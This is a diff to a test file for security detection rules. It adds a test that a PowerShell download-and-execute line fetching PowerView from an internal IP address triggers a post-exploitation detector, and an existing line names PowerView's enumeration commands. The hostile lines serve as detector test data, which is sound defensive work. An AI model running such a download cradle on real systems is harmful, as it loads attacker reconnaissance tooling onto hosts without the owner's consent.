@@ -80,6 +80,8 @@ test('Space_Delimited_Hex_Payload: hex bytes, not a run of decimal numbers', () 
 test('PostEx_Tool_Reference: PowerView the tool, not Powerview the town', () => {
   assert.ok(fired('Import-Module .\\PowerView.ps1; Get-NetUser\n', 'plaintext').has('PostEx_Tool_Reference'));
   assert.ok(!fired('<City lic="5266">Powerview</City>\n', 'plaintext').has('PostEx_Tool_Reference'));
+  // Its script, however it is spelt.
+  assert.ok(fired('IEX (New-Object Net.WebClient).DownloadString("http://10.0.0.5/powerview.ps1")\n', 'plaintext').has('PostEx_Tool_Reference'));
 });
 
 // Minimal ELF: magic, e_type at offset 16 (1 = relocatable / .ko, 2 = exec,
